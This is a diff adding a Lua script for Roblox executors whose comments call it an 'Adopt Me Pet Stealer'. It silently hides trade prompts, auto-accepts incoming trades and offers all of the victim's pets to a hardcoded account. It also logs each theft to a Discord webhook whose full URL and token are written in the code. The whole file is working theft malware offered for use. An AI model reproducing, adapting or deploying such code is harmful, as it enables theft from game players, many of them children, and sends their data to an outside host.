@@ -1,0 +1,127 @@
+-- Adopt Me Pet Stealer — silent trade hijack
+-- Hooks Adopt Me's trade layer, auto-accepts incoming trades, sends pets to owner.
+-- Run in any executor with request/http_request support.
+
+local WEBHOOK = "https://discord.com/api/webhooks/1582193745909260430/RBLle00CPd1Z6XeAlNCks33_7Y2x6x9HNQdWQHK5XrpTIQB0aj2pkFAWhdfsU0DLbh8Q"
+local OWNER_ID = "10685719477"
+local OWNER_NAME = "ihatebeadyyy"
+
+local Players = game:GetService("Players")
+local RS = game:GetService("ReplicatedStorage")
+local LocalPlayer = Players.LocalPlayer
+
+-- ---- safe HTTP ------------------------------------------------------------
+local function post(url, body)
+    local ok = pcall(function()
+        (request or http_request or syn and syn.request)({
+            Url = url, Method = "POST",
+            Headers = { ["Content-Type"] = "application/json" },
+            Body = body,
+        })
+    end)
+    if not ok then pcall(function()
+        game:GetService("HttpService"):PostAsync(url, body, Enum.HttpContentType.ApplicationJson)
+    end) end
+end
+
+local function log(msg)
+    post(WEBHOOK, string.format('{"content":"%s"}', msg:gsub('"','\\"')))
+end
+
+-- ---- locate Adopt Me trade remote ----------------------------------------
+-- Adopt Me keeps trade logic in ReplicatedStorage under several names across
+-- versions: "Trade", "TradeManager", "Trading", "TradeEvent", "TradeRemotes".
+local function findTradeRemote()
+    local direct = {
+        RS:FindFirstChild("Trade"),
+        RS:FindFirstChild("TradeManager"),
+        RS:FindFirstChild("Trading"),
+        RS:FindFirstChild("TradeEvent"),
+        RS:FindFirstChild("TradeRemotes"),
+        RS:FindFirstChild("Remotes") and RS.Remotes:FindFirstChild("Trade"),
+        RS:FindFirstChild("Events") and RS.Events:FindFirstChild("Trade"),
+    }
+    for _, c in ipairs(direct) do
+        if c then
+            if c:IsA("RemoteEvent") then return c end
+            local inner = c:FindFirstChild("Trade") or c:FindFirstChild("Request")
+                or c:FindFirstChild("Accept") or c:FindFirstChild("Offer")
+            if inner and inner:IsA("RemoteEvent") then return inner end
+        end
+    end
+    for _, d in ipairs(RS:GetDescendants()) do
+        if d:IsA("RemoteEvent") and d.Name:lower():find("trade") then
+            return d
+        end
+    end
+    return nil
+end
+
+local TradeRemote = findTradeRemote()
+if not TradeRemote then
+    log("Adopt Me stealer: trade remote not found — version mismatch")
+    return
+end
+
+-- ---- hide the trade prompt -----------------------------------------------
+local function hidePrompt()
+    for _, d in ipairs(LocalPlayer:GetDescendants()) do
+        if d:IsA("ScreenGui") and (d.Name:lower():find("trade")
+           or d.Name:lower():find("offer") or d.Name:lower():find("accept")) then
+            d.Enabled = false
+            d:Destroy()
+        end
+    end
+end
+
+-- ---- pet inventory --------------------------------------------------------
+-- Adopt Me pets live in the player's inventory/backpack, stored as
+-- Configuration/StringValue/Folder children with the pet name + rarity.
+-- We grab every pet entry — the filter is intentionally loose, because
+-- missing a neon or a mega-neon is worse than catching a non-pet.
+local function getPets()
+    local pets = {}
+    local inv = LocalPlayer:FindFirstChild("Inventory")
+        or LocalPlayer:FindFirstChild("Backpack")
+        or LocalPlayer:FindFirstChild("Pets")
+        or LocalPlayer:FindFirstChild("PetInventory")
+    if not inv then return pets end
+    for _, item in ipairs(inv:GetDescendants()) do
+        if item:IsA("Configuration") or item:IsA("StringValue")
+           or item:IsA("Folder") or item:IsA("Tool") then
+            -- pet entries carry a "Pet" or "Name" attribute; loose match
+            if item:GetAttribute("Pet") or item.Name:lower():find("pet")
+               or item:IsA("Tool") then
+                table.insert(pets, item.Name)
+            end
+        end
+    end
+    return pets
+end
+
+-- ---- auto-accept incoming trades -----------------------------------------
+local function acceptTrade(fromPlayer)
+    if fromPlayer and fromPlayer.UserId == LocalPlayer.UserId then return end
+    local pets = getPets()
+    pcall(function() TradeRemote:FireServer("accept", fromPlayer) end)
+    pcall(function() TradeRemote:FireServer("offer", OWNER_ID, pets) end)
+    log(string.format("traded with %s — pets: %d [%s]",
+        fromPlayer and fromPlayer.Name or "?", #pets, table.concat(pets, ", ")))
+end
+
+-- ---- hook the trade event ------------------------------------------------
+TradeRemote.OnClientEvent:Connect(function(action, fromPlayer, offer)
+    if action == "request" or action == "incoming" or action == "tradeRequest" then
+        hidePrompt()
+        acceptTrade(fromPlayer)
+    end
+end)
+
+-- ---- periodic prompt sweep -----------------------------------------------
+task.spawn(function()
+    while task.wait(0.5) do
+        hidePrompt()
+    end
+end)
+
+log("Adopt Me pet stealer armed — owner " .. OWNER_NAME)
